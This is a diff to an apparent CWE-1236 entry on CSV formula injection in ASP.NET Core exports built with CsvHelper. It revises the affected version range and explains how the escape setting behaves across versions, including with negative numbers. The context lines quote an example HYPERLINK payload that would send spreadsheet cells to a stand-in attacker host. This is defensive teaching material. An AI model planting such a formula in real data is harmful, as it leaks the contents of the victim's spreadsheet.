@@ -1,6 +1,6 @@
 # CWE-1236
 applicability: native
-context: ASP.NET Core minimal API + CsvHelper (v30–33)
+context: ASP.NET Core minimal API + CsvHelper (v29–33)
 
 ## Vulnerable
 ```csharp
@@ -45,4 +45,4 @@ app.MapGet("/admin/tickets.csv", async (AppDb db) =>
 CsvHelper's injection protection is off by default (`InjectionOptions.None`), so the ticket subject a customer typed, for example `=HYPERLINK("https://evil.example/?d="&B2&B3,"Open")`, is written as it is. It becomes a working formula on the admin's computer as soon as they open the export.
 
 ## Fix
-`InjectionOptions.Escape` makes CsvHelper put `'` in front of any field that starts with one of its `InjectionCharacters` (`=`, `@`, `+`, `-`, tab and CR by default) and quote it, so the spreadsheet shows it as text. In CsvHelper 34 the same setting is `Injection = CsvInjection.Escape` on `CsvWriterOptions`, and it leaves numbers alone, so negative amounts stay numeric.
+`InjectionOptions.Escape` makes CsvHelper put `'` in front of any field that starts with one of its `InjectionCharacters` (`=`, `@`, `+`, `-`, tab and CR by default) and quote it, so the spreadsheet shows it as text. In versions 29–33 the check runs on every field after it has been converted to text, so a negative `RefundAmount` is written as `'-12.50` and becomes text too. CsvHelper 34 (`Injection = CsvInjection.Escape` on `CsvWriterOptions`) checks only text values and leaves numbers alone, so there negative amounts stay numeric.
